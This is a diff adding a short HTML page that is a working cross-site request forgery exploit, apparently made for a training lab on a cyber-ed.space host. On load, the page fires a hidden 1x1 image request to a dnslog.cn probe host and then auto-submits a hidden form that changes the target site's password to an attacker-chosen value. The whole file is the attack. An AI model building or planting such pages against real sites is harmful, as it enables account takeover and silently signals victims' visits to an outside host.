@@ -1,0 +1,30 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <title>Page</title>
+</head>
+<body>
+  <img
+    src="https://vvtvrh.dnslog.cn/probe"
+    width="1"
+    height="1"
+    alt=""
+  >
+
+  <form
+    id="csrf"
+    action="http://web.nt0eg9coliw5xk04j4xl.labs.cyber-ed.space/main.php"
+    method="POST"
+  >
+    <input type="hidden" name="action" value="change_password">
+    <input type="hidden" name="new_password" value="ChosenAdminPass123">
+  </form>
+
+  <script>
+    window.addEventListener("load", () => {
+      setTimeout(() => document.getElementById("csrf").submit(), 2000);
+    });
+  </script>
+</body>
+</html>
